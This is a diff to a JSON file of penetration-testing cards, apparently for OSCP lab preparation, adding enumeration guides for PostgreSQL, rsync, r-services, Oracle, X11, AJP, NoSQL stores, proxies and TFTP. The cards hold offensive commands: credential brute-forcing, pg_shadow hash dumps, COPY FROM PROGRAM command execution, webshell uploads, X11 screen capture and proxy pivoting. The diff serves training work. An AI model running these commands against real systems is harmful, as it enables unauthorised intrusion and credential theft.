@@ -838,7 +838,7 @@
    }
   ],
   "expected": "The Services panel lists the guides matching your recorded ports — SMB, HTTP, LDAP and so on — each linking straight to its card.",
-  "interpretation": "Work the services in order of likely payoff rather than port number: web and SMB are where most OSCP standalone footholds come from, and an unusual high-numbered service is often the intended route precisely because it is unusual. Nothing is hidden by recording services — every guide stays reachable from the tabs, so a guide not listed here is one click away, not gone.",
+  "interpretation": "Work the services in order of likely payoff rather than port number: web and SMB are where most OSCP standalone footholds come from, and an unusual high-numbered service is often the intended route precisely because it is unusual. Nothing is hidden by recording services — every guide stays reachable from the tabs, so a guide not listed here is one click away, not gone. Work them in order of payoff, not port number. First the services that take a credential and give code execution — WinRM, SSH, RDP, MSSQL, PostgreSQL, VNC — because if a credential you already hold works there, you are done and everything else was wasted time. Second the file services that need no credential at all: SMB, FTP, NFS, rsync and TFTP, where anonymous read or write is common and a writable share is a foothold. Third the web, which is the largest surface and the slowest, so it goes after the quick wins rather than before them. Fourth the services that pay in information rather than access — LDAP, SNMP, DNS, finger and X11 — because the usernames and config they leak feed every attack above. Fifth anything that changes your network position: an open proxy or a SOCKS relay is worth more than a single finding because it expands what you can reach. Last the legacy trust services, r-services and the like, which need no password at all when they are present and are nearly always a deliberate signpost when they are.",
   "decision": [
    {
     "set": "done_find",
@@ -1228,7 +1228,8 @@
    "80",
    "443",
    "8080",
-   "8443"
+   "8443",
+   "8006"
   ]
  },
  {
@@ -2138,7 +2139,15 @@
    "when": "port 3306, 1433 or another database port is open"
   },
   "ports": [
-   "1433"
+   "1433",
+   "3306"
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-postgres",
+    "title": "PostgreSQL enumeration (5432)",
+    "why": "the third database engine, which this card does not cover"
+   }
   ]
  },
  {
@@ -3044,6 +3053,650 @@
   "conditional": {
    "when": "a web service on this host is WordPress - wp-content paths, wp-login.php, or a generator tag"
   }
+ },
+ {
+  "id": "v6-svc-postgres",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "PostgreSQL enumeration (5432)",
+  "ports": [
+   "5432"
+  ],
+  "objective": "Find out whether this PostgreSQL will accept a login you can guess or already hold, and if it will, whether that login reaches command execution or only data.",
+  "description": "PostgreSQL is the database the standalone set forgets. Default and reused credentials are common, and a superuser login reaches COPY ... FROM PROGRAM, which is command execution as the postgres user.",
+  "prereqs": [
+   {
+    "text": "Port 5432 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script pgsql-brute -p 5432 $IP",
+    "explanation": "Tries the common PostgreSQL credential pairs and reports any that authenticate"
+   },
+   {
+    "cmd": "psql \"postgresql://postgres:postgres@$IP:5432/postgres\" -c '\\l'",
+    "explanation": "The single most productive guess first — postgres/postgres — and \\l lists every database if it lands"
+   },
+   {
+    "cmd": "psql -h $IP -U postgres -c '\\du'",
+    "explanation": "Prompts for the password and lists roles, so you can see which account is superuser before spending time on it"
+   },
+   {
+    "cmd": "psql -h $IP -U postgres -c \"SELECT usename, passwd FROM pg_shadow\"",
+    "explanation": "Superuser only — dumps the stored MD5 hashes, which crack offline and are often reused for the system account"
+   }
+  ],
+  "expected": "pgsql-brute prints each credential pair it tried with Valid credentials or an error. A successful psql prints the database or role table and drops you at a psql prompt; a failure prints FATAL: password authentication failed for user, or Connection refused if the service is bound to localhost only.",
+  "interpretation": "A PostgreSQL that answers from the network at all is already a finding — it is usually meant to be loopback-only. Default credentials matter more than the version here: postgres/postgres and postgres with an empty password are both common on lab builds. If you get in as a superuser, go straight for COPY ... FROM PROGRAM rather than reading tables, because that is command execution as the postgres system user and usually the shortest path to a foothold. A non-superuser login is still worth working: read every database for application credentials, which are frequently reused for SSH or the web app. Remember PostgreSQL hashes in pg_shadow are md5 of password+username, so give hashcat mode 11100 and the username, not the bare hash.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A login works — record the credential and whether it is superuser"
+   },
+   {
+    "set": "done_none",
+    "when": "Every credential tried was refused and no anonymous access is possible"
+   },
+   {
+    "set": "working",
+    "when": "Logged in and still reading through the databases"
+   },
+   {
+    "set": "review",
+    "when": "The service answers but you have not finished testing credentials against it"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "psql -h $IP -U postgres -c \"CREATE TABLE cmd_exec AS SELECT 'x' AS output\" -c \"COPY cmd_exec FROM PROGRAM 'id'\" -c \"SELECT * FROM cmd_exec\"",
+    "explanation": "Superuser command execution — creates a one-column table, runs the command into it and reads the result back. Swap id for a reverse shell one-liner once it works"
+   },
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt postgres://$IP",
+    "explanation": "Fuller credential attack if the nmap script found nothing and you have a user list worth trying"
+   },
+   {
+    "cmd": "psql -h $IP -U postgres -c \"SELECT pg_read_file('/etc/passwd')\"",
+    "explanation": "Superuser arbitrary file read when command execution is blocked"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v3-web-2",
+    "title": "SQL injection — PostgreSQL techniques",
+    "why": "the same engine reached through a web application instead"
+   }
+  ]
+ },
+ {
+  "id": "v6-svc-rsync",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "rsync enumeration (873)",
+  "ports": [
+   "873"
+  ],
+  "objective": "List the rsync modules this host exports and find out whether any of them can be read, or written, without a credential.",
+  "description": "rsync on 873 frequently exports modules anonymously. Reading one gives you the filesystem it points at; writing to one that lands somewhere useful gives you a foothold.",
+  "prereqs": [
+   {
+    "text": "Port 873 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script rsync-list-modules -p 873 $IP",
+    "explanation": "Lists the exported module names without needing the rsync client syntax"
+   },
+   {
+    "cmd": "rsync --list-only \"rsync://$IP/\"",
+    "explanation": "The same list from the client, which also shows each module comment"
+   },
+   {
+    "cmd": "rsync --list-only \"rsync://$IP/<MODULE>/\"",
+    "explanation": "Lists the contents of one module — if this works without a password the module is anonymous"
+   },
+   {
+    "cmd": "rsync -av \"rsync://$IP/<MODULE>/\" ./loot-rsync/",
+    "explanation": "Pulls the whole module down for offline review, preserving permissions so you can see what was world-readable"
+   }
+  ],
+  "expected": "The module list prints one name per line with an optional comment after a tab. A readable module lists files like ls -l; an unreadable one returns @ERROR: access denied or prompts for a password. Writing returns nothing on success.",
+  "interpretation": "Treat an anonymous rsync module as an arbitrary filesystem read of whatever path it exports, and check what that path is before anything else — a module rooted at / or at a home directory is a foothold, one rooted at a backup folder is credentials. Always test write as well as read: rsync modules are often exported read-write by accident, and a writable module pointing at a home directory means dropping your key into .ssh/authorized_keys, while one pointing at a web root means a webshell. If the module asks for a password, the credential is in rsyncd.secrets on the target, so note it and come back after any file read elsewhere. Do not skip this because the port looks dull — 873 is one of the highest-yield unauthenticated services in the lab set.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A module is readable or writable — record which, and the path it exports"
+   },
+   {
+    "set": "done_none",
+    "when": "Every module requires a credential you do not have"
+   },
+   {
+    "set": "working",
+    "when": "Still pulling or reviewing module contents"
+   },
+   {
+    "set": "review",
+    "when": "Modules listed but not yet each tested for read and write"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rsync -av ./shell.php \"rsync://$IP/<MODULE>/shell.php\"",
+    "explanation": "Write test — if the module exports a web root this is a webshell straight away"
+   },
+   {
+    "cmd": "rsync -av \"rsync://user@$IP/<MODULE>/\" ./loot-rsync/",
+    "explanation": "Authenticated form once you have found a credential in rsyncd.secrets or elsewhere"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v3-sa-8",
+    "title": "NFS enumeration (2049)",
+    "why": "the other unauthenticated network filesystem to check on the same host"
+   }
+  ]
+ },
+ {
+  "id": "v6-svc-runix",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "Legacy UNIX services — finger, rexec, rlogin, rsh (79, 512-514)",
+  "ports": [
+   "79",
+   "512",
+   "513",
+   "514"
+  ],
+  "objective": "Enumerate usernames through finger and find out whether the r-services will hand you a session with no password at all.",
+  "description": "The r-services trust a client-supplied username when .rhosts or hosts.equiv is permissive, which is authentication bypass rather than a credential attack. finger on 79 enumerates users and often leaks who is logged in and from where.",
+  "prereqs": [
+   {
+    "text": "Any of ports 79, 512, 513 or 514 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script finger,rexec-brute,rlogin-brute -p 79,512,513,514 $IP",
+    "explanation": "Fingerprints all four at once — the finger script dumps the user list and the brute scripts report any account that authenticates"
+   },
+   {
+    "cmd": "finger @$IP",
+    "explanation": "Lists the currently logged-in users, including the host they came from"
+   },
+   {
+    "cmd": "finger root@$IP",
+    "explanation": "Queries one account — a reply confirms the account exists and often prints its home directory and shell"
+   },
+   {
+    "cmd": "rlogin -l root $IP",
+    "explanation": "The authentication bypass — if the target trusts your host for root you get a shell with no password"
+   }
+  ],
+  "expected": "finger prints a Login/Name/Tty/Idle table, or \"no one logged on\" for an empty host; a query for a non-existent user prints \"no such user\". rlogin either drops straight to a shell prompt, asks for a password, or prints \"Permission denied\".",
+  "interpretation": "Finding these services at all tells you the host is old or deliberately misconfigured, and on an exam box that is a signpost rather than an accident. Work finger first because it is free username enumeration, and feed those names into every other service on the host — a user list is worth more than a shell on one service. For the r-services the question is never the password, it is whether the target trusts you: try root and every username finger gave you, because .rhosts entries are per-account and a trust for a service account is as useful as one for root. rsh is the one to try last and the one most likely to work non-interactively. If rlogin asks for a password, stop and treat it as a normal credential attack rather than grinding it — the trust relationship is the vulnerability, not the password.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A session was granted without a password, or finger produced a usable username list"
+   },
+   {
+    "set": "done_none",
+    "when": "finger is closed or empty and every r-service demanded a password"
+   },
+   {
+    "set": "working",
+    "when": "Still working through usernames against the r-services"
+   },
+   {
+    "set": "review",
+    "when": "Usernames collected but not yet tried against the other services on this host"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rsh $IP -l root id",
+    "explanation": "Non-interactive form — runs one command, which is the quickest confirmation that the trust exists"
+   },
+   {
+    "cmd": "for u in root admin test user guest; do finger \"$u@$IP\"; done",
+    "explanation": "Sweeps a short list of likely accounts when the bare finger @ query returns nothing"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v3-sa-5",
+    "title": "SSH enumeration (22)",
+    "why": "where the usernames you just collected are worth trying next"
+   }
+  ]
+ },
+ {
+  "id": "v6-svc-oracle",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "Oracle TNS enumeration (1521)",
+  "ports": [
+   "1521"
+  ],
+  "objective": "Recover the Oracle SID and version so that a credential attack against the listener becomes possible at all.",
+  "description": "Oracle on 1521 needs a SID before you can authenticate, so enumeration is a two-stage job: find the SID, then attack credentials. Kali ships tnscmd10g and the nmap TNS scripts but not sqlplus or odat.",
+  "prereqs": [
+   {
+    "text": "Port 1521 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script oracle-tns-version,oracle-sid-brute -p 1521 $IP",
+    "explanation": "Reports the listener version and brute-forces the SID, which is the blocker for everything that follows"
+   },
+   {
+    "cmd": "tnscmd10g version -h $IP",
+    "explanation": "Talks TNS directly and prints the listener banner including the exact version string"
+   },
+   {
+    "cmd": "tnscmd10g status -h $IP",
+    "explanation": "Dumps the listener status, which on an unpatched listener leaks the SID, the service names and the install path"
+   },
+   {
+    "cmd": "searchsploit oracle tns",
+    "explanation": "Older listeners have unauthenticated issues worth checking before spending time on credentials"
+   }
+  ],
+  "expected": "oracle-sid-brute prints each SID it finds on its own line, or nothing at all if the listener refuses. tnscmd10g prints a raw TNS packet dump with the version and, on a permissive listener, the full status block; a hardened listener answers with an error such as TNS-01189.",
+  "interpretation": "No SID means no credential attack, so if oracle-sid-brute and the status command both come back empty, this service is a dead end unless you find the SID elsewhere — in a config file, a connection string in web source, or a backup. Treat the version string seriously here in a way you would not for most services, because Oracle listener bugs are version-specific and several are unauthenticated. Note the gap in tooling before you plan around it: this Kali has no sqlplus and no odat, so once you have a SID and a credential you will be authenticating from a different tool or installing one, and that is worth knowing before you commit time. Default account pairs such as scott/tiger and system/manager are still the first thing to try.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A SID was recovered — record it, then move to credential attacks"
+   },
+   {
+    "set": "done_none",
+    "when": "The listener refuses SID enumeration and no SID is available from elsewhere"
+   },
+   {
+    "set": "working",
+    "when": "SID found and credentials are being tested"
+   },
+   {
+    "set": "review",
+    "when": "The listener answers but enumeration is incomplete"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -Pn --script oracle-brute --script-args oracle-brute.sid=XE -p 1521 $IP",
+    "explanation": "Credential attack once the SID is known — substitute the SID you recovered for XE"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "install": "sqlplus and odat are not installed on this Kali. odat comes from GitHub (odat.sh) and sqlplus from the Oracle Instant Client; install only if a SID and credential make it worth the time."
+ },
+ {
+  "id": "v6-svc-x11",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "X11 enumeration (6000-6010)",
+  "ports": [
+   "6000"
+  ],
+  "objective": "Find out whether this X server accepts connections from your host, which would let you read the victim's screen and keyboard.",
+  "description": "An X server with access control disabled accepts any client. That is a full compromise of the desktop session: screenshots, keystrokes and the ability to open windows, all without a credential.",
+  "prereqs": [
+   {
+    "text": "Port 6000 or a nearby port in 6000-6010 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script x11-access -p 6000-6010 $IP",
+    "explanation": "Reports whether the server grants access to your host — X server access is granted is the result you want"
+   },
+   {
+    "cmd": "xwd -root -display $IP:0 -out /tmp/x11-$IP.xwd",
+    "explanation": "Captures the whole root window, which is a screenshot of whatever the logged-in user is doing"
+   },
+   {
+    "cmd": "convert /tmp/x11-$IP.xwd /tmp/x11-$IP.png",
+    "explanation": "Converts the X dump into a PNG you can actually open and attach as evidence"
+   },
+   {
+    "cmd": "xdotool search --name . getwindowname %@ 2>/dev/null",
+    "explanation": "Lists the window titles on the target display, which names the applications in use without needing a screenshot"
+   }
+  ],
+  "expected": "x11-access prints \"X server access is granted\" when access control is off, and nothing useful when it is on. xwd writes a file silently on success and prints \"No protocol specified\" or \"Can't open display\" on refusal.",
+  "interpretation": "The display number matters: port 6000 is display :0, 6001 is :1 and so on, so an open 6005 means you want $IP:5 and not $IP:0. A screenshot is the fastest proof and often the fastest credential — people leave password managers, terminals and config files open. If access is granted, capture a screenshot first as evidence and then look for a terminal window, because keystroke capture against a shell session gives you commands and passwords as they are typed. Access control being off is a real finding in its own right even when the screen is a lock screen, so record it either way. Note that xspy is not on this Kali, so keystroke capture needs a different tool or a manual approach.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Access granted — a screenshot or window list was captured"
+   },
+   {
+    "set": "done_none",
+    "when": "The X server refuses connections from your host"
+   },
+   {
+    "set": "working",
+    "when": "Access granted and the session is still being examined"
+   },
+   {
+    "set": "review",
+    "when": "The port answers but access has not been confirmed either way"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "xdotool key --window \"$WID\" --clearmodifiers --delay 100 ctrl+alt+t",
+    "explanation": "Interacts with the session directly once access is granted — opens a terminal on the victim desktop. Noisy, so use it late"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "install": "xspy is not packaged on this Kali; xwd, convert and xdotool are installed and cover screenshot and window enumeration."
+ },
+ {
+  "id": "v6-svc-ajp",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "AJP / Ghostcat enumeration (8009)",
+  "ports": [
+   "8009"
+  ],
+  "objective": "Confirm the AJP connector is reachable and decide whether Ghostcat gives you file read, or file read plus execution.",
+  "description": "Port 8009 is the Tomcat AJP connector. CVE-2020-1938 (Ghostcat) reads any file under the web root through it without a credential, and becomes code execution when the application lets you upload a file of any type.",
+  "prereqs": [
+   {
+    "text": "Port 8009 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script ajp-methods,ajp-auth -p 8009 $IP",
+    "explanation": "Confirms the connector speaks AJP and reports the HTTP methods it allows"
+   },
+   {
+    "cmd": "nmap -Pn -sV -p 8009,8080,8443 $IP",
+    "explanation": "AJP almost never stands alone — find the HTTP connector beside it, because that is where the application lives"
+   },
+   {
+    "cmd": "searchsploit ghostcat",
+    "explanation": "Locates a working CVE-2020-1938 exploit; the nmap script for it is not shipped with this Kali"
+   },
+   {
+    "cmd": "curl -s -I \"http://$IP:8080/\"",
+    "explanation": "Fingerprints the paired HTTP connector so you know the application context to target with the file read"
+   }
+  ],
+  "expected": "ajp-methods prints the supported methods such as GET, POST, HEAD. A successful Ghostcat read returns the raw contents of the requested file — WEB-INF/web.xml is the standard proof. A patched or non-Tomcat service returns an error or nothing.",
+  "interpretation": "The read is scoped to the web application root, so WEB-INF/web.xml is the file to prove it with and the file most likely to hold a database credential or a hard-coded path. Ghostcat becomes execution only when you can first place a file on the host — any file of any extension, because the AJP read will interpret a .txt or an uploaded image as JSP. So the question after confirming the read is always \"what on this host lets me write a file\", and the answer is usually an upload feature on the paired 8080 application. Do not treat 8009 as a dead end because it is not HTTP: it is one of the few unauthenticated file reads in the standalone set, and finding a credential in web.xml often unlocks the Tomcat manager you could not log into.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Ghostcat file read confirmed — record what was read and whether a write primitive exists"
+   },
+   {
+    "set": "done_none",
+    "when": "The connector is patched or refuses, and the paired HTTP port gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "Reading files through AJP and chasing a write primitive"
+   },
+   {
+    "set": "review",
+    "when": "AJP confirmed but the read has not been tested"
+   }
+  ],
+  "alternatives": [],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v3-web-17",
+    "title": "Tomcat manager exploitation",
+    "why": "where a credential recovered from web.xml is spent"
+   }
+  ],
+  "install": "The nmap script http-vuln-cve2020-1938 is not shipped on this Kali — use searchsploit to find a standalone Ghostcat exploit instead."
+ },
+ {
+  "id": "v6-svc-nosql",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "Elasticsearch / MongoDB / CouchDB enumeration (9200, 27017, 5984)",
+  "ports": [
+   "9200",
+   "27017",
+   "5984"
+  ],
+  "objective": "Find out whether these data stores are exposed without authentication, and read what they hold.",
+  "description": "Elasticsearch, MongoDB and CouchDB all default to no authentication, and all three are frequently bound to every interface by mistake. Exposed, they are a full read of the application data — which is usually where the credentials are.",
+  "prereqs": [
+   {
+    "text": "Any of ports 9200, 27017 or 5984 open on this host",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "curl -s \"http://$IP:9200/\"",
+    "explanation": "Elasticsearch returns a JSON banner with the cluster name and exact version when it is open"
+   },
+   {
+    "cmd": "curl -s \"http://$IP:9200/_cat/indices?v\"",
+    "explanation": "Lists every index with its document count — the fastest way to see what data is held"
+   },
+   {
+    "cmd": "nmap -Pn --reason --script mongodb-info,couchdb-databases -p 27017,5984 $IP",
+    "explanation": "Fingerprints MongoDB and lists CouchDB databases without needing a client, neither of which is installed here"
+   },
+   {
+    "cmd": "curl -s \"http://$IP:5984/_all_dbs\"",
+    "explanation": "CouchDB returns a JSON array of every database name when authentication is off"
+   }
+  ],
+  "expected": "An open Elasticsearch returns a JSON object containing name, cluster_name and a version block; a protected one returns 401 with a security_exception. mongodb-info prints the server version and build info, or an authentication error. CouchDB returns a JSON array such as [\"_users\",\"_replicator\"], or {\"error\":\"unauthorized\"}.",
+  "interpretation": "Version matters most for Elasticsearch, where older releases have unauthenticated code execution worth searchsploiting the moment you have the number. For all three, the real prize is the data rather than the service: search the indexes and collections for password, token, secret and user, because an application data store is where reused credentials live and those credentials are what move you onto the host or into the domain. CouchDB additionally exposes an admin API, so check whether you can create a user — on an unauthenticated instance that is often a route to the Futon interface and from there to configuration. Treat any of these answering from the network as a finding to record even if the data looks dull, because it is almost never intended.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A store answered without authentication — record the version and what the data holds"
+   },
+   {
+    "set": "done_none",
+    "when": "All three require authentication you do not have"
+   },
+   {
+    "set": "working",
+    "when": "Reading through indexes or collections"
+   },
+   {
+    "set": "review",
+    "when": "A store answers but the data has not been reviewed"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "curl -s \"http://$IP:9200/_search?pretty&size=100\"",
+    "explanation": "Dumps the first hundred documents across every index for a quick look at what is stored"
+   },
+   {
+    "cmd": "curl -s \"http://$IP:5984/_all_dbs\" -u admin:admin",
+    "explanation": "CouchDB with the default credential pair, worth one try when the anonymous call returns unauthorized"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v3-web-5",
+    "title": "SQL injection — NoSQL injection (MongoDB)",
+    "why": "the same engine reached through a web application instead"
+   }
+  ],
+  "install": "No mongosh or mongo client is installed on this Kali — the nmap mongodb-info script covers fingerprinting, and deeper work needs a client installed first."
+ },
+ {
+  "id": "v6-svc-proxy",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "Open proxy enumeration (3128, 1080, 8080)",
+  "ports": [
+   "3128"
+  ],
+  "objective": "Find out whether this proxy will relay your traffic, which would turn it into a route to hosts and ports you cannot otherwise reach.",
+  "description": "Squid and other forward proxies are usually meant for outbound traffic from inside, but when they accept your requests they will happily fetch the target's own localhost and its neighbours. That changes your network position, which is worth more than most single findings.",
+  "prereqs": [
+   {
+    "text": "Port 3128, 1080 or 8080 open and fingerprinted as a proxy",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script http-open-proxy,socks-open-proxy -p 3128,1080,8080 $IP",
+    "explanation": "Tests whether the proxy relays to an external host, which is the definition of open"
+   },
+   {
+    "cmd": "curl -s -I -x \"http://$IP:3128\" \"http://127.0.0.1/\"",
+    "explanation": "Asks the proxy to fetch the target's OWN loopback — services bound to localhost become reachable this way"
+   },
+   {
+    "cmd": "curl -s -x \"http://$IP:3128\" \"http://127.0.0.1:8080/\"",
+    "explanation": "The same trick against a second internal port; iterate the ports your scan could not see"
+   },
+   {
+    "cmd": "curl -s -I -x \"http://$IP:3128\" \"http://$SUBNET.1/\"",
+    "explanation": "Reaches a neighbouring host through the proxy, which tests whether it gets you across the segment"
+   }
+  ],
+  "expected": "A relayed request returns the real HTTP response headers from the fetched resource. A refusal returns a Squid error page — ERR_ACCESS_DENIED with \"Access control configuration prevents your request\" — which is HTML with a 403, not a connection failure.",
+  "interpretation": "Read the failure mode carefully, because a Squid error page means the proxy is alive and talking to you and only the ACL is refusing — different ACLs often apply to different destinations, so a denial for an external site does not predict a denial for 127.0.0.1. Fetching the target's own loopback is the highest-value use and the one people forget: an admin panel bound to localhost is invisible to your port scan and wide open through the proxy. Treat a working proxy as a pivot rather than a finding to tick off, and feed it into proxychains so your other tooling can use it. It will not carry every protocol, so expect HTTP to work and most else not to.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The proxy relays — record what it reaches that you could not reach directly"
+   },
+   {
+    "set": "done_none",
+    "when": "Every destination tested was refused by the ACL"
+   },
+   {
+    "set": "working",
+    "when": "Enumerating what is reachable through the proxy"
+   },
+   {
+    "set": "review",
+    "when": "The proxy answers but only one destination has been tried"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "for p in 22 80 443 3306 5432 8000 8080 8888 9000; do curl -s -o /dev/null -w \"%{http_code} 127.0.0.1:$p\\n\" -x \"http://$IP:3128\" \"http://127.0.0.1:$p/\"; done",
+    "explanation": "Sweeps the target loopback through the proxy and prints a status code per port — an internal port scan with curl"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v3-ref-3b",
+    "title": "Proxychains configuration",
+    "why": "how to point the rest of your tooling through the proxy you just found"
+   }
+  ]
+ },
+ {
+  "id": "v6-svc-tftp",
+  "phase": "Standalone: Service Enumeration",
+  "env": "kali",
+  "kind": "check",
+  "title": "TFTP enumeration (69 UDP)",
+  "ports": [
+   "69"
+  ],
+  "objective": "Find out whether this TFTP server will hand you a file, or accept one, with no authentication at all.",
+  "description": "TFTP has no authentication by design and runs over UDP, so it is missed by a default TCP scan. Where it exists it is usually serving device configuration or boot images, and those hold credentials.",
+  "prereqs": [
+   {
+    "text": "Port 69/UDP open on this host, found by the UDP scan",
+    "need": "scan"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nmap -Pn -sU --reason --script tftp-enum -p 69 $IP",
+    "explanation": "Tries a built-in list of common TFTP filenames and reports each one that exists"
+   },
+   {
+    "cmd": "tftp $IP -c get running-config",
+    "explanation": "Pulls a network device configuration, which is the single most valuable file TFTP commonly serves"
+   },
+   {
+    "cmd": "tftp $IP -c get /etc/passwd",
+    "explanation": "Tests whether the server is scoped to a directory or will serve arbitrary paths"
+   },
+   {
+    "cmd": "tftp $IP -c put shell.php",
+    "explanation": "Write test — if the TFTP root is inside a web root this is a webshell with no credential"
+   }
+  ],
+  "expected": "A successful get writes the file into your current directory and prints a transfer summary with the byte count. A missing file or a refusal usually just times out, because TFTP over UDP gives no error for most failures — silence is the normal failure mode here.",
+  "interpretation": "The silent failure is the thing to plan around: you cannot distinguish \"file not found\" from \"server ignored me\", so TFTP is a guessing game and the nmap filename list is worth more than manual attempts. Because there is no authentication, the only question is what the server root contains and whether it is writable. Where TFTP appears alongside a web server, always test the write, because a shared root is the standard misconfiguration and it is an unauthenticated foothold. Remember this port only appears if you ran the UDP scan — if you have not, that is the gap, not this service.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A file was retrieved or a write succeeded"
+   },
+   {
+    "set": "done_none",
+    "when": "Nothing in the filename list exists and writes are refused"
+   },
+   {
+    "set": "working",
+    "when": "Still guessing filenames or testing the write"
+   },
+   {
+    "set": "review",
+    "when": "The service answers but the write has not been tested"
+   }
+  ],
+  "alternatives": [],
+  "links": [],
+  "tools": [],
+  "seeAlso": [
+   {
+    "id": "v4-recon-udp",
+    "title": "UDP scanning",
+    "why": "the scan that has to run before this port is ever seen"
+   }
+  ]
  },
  {
   "id": "v3-sa-web0",
@@ -16006,7 +16659,7 @@
    }
   ],
   "expected": "Either a service that accepts your domain credential — a [+] from nxc on mssql or winrm, a login that works on a web app — or confirmation that none of them do.",
-  "interpretation": "The AD set is still a set of machines, and the usual way onto a member server is an ordinary service, not a domain attack. Work the services in order of likely payoff: WinRM and MSSQL first because a domain credential often just works there, then web, then the rest. If nothing accepts the credential you hold, that is a result — it points you back at the domain path (roasting, ACLs, delegation) rather than at this host. Nothing here is hidden: every service guide is reachable from the Standalone tabs whether or not the port is recorded.",
+  "interpretation": "The AD set is still a set of machines, and the usual way onto a member server is an ordinary service, not a domain attack. Work the services in order of likely payoff: WinRM and MSSQL first because a domain credential often just works there, then web, then the rest. If nothing accepts the credential you hold, that is a result — it points you back at the domain path (roasting, ACLs, delegation) rather than at this host. Nothing here is hidden: every service guide is reachable from the Standalone tabs whether or not the port is recorded. Work them in order of payoff, not port number. First the services that take a credential and give code execution — WinRM, SSH, RDP, MSSQL, PostgreSQL, VNC — because if a credential you already hold works there, you are done and everything else was wasted time. Second the file services that need no credential at all: SMB, FTP, NFS, rsync and TFTP, where anonymous read or write is common and a writable share is a foothold. Third the web, which is the largest surface and the slowest, so it goes after the quick wins rather than before them. Fourth the services that pay in information rather than access — LDAP, SNMP, DNS, finger and X11 — because the usernames and config they leak feed every attack above. Fifth anything that changes your network position: an open proxy or a SOCKS relay is worth more than a single finding because it expands what you can reach. Last the legacy trust services, r-services and the like, which need no password at all when they are present and are nearly always a deliberate signpost when they are.",
   "decision": [
    {
     "set": "done_find",
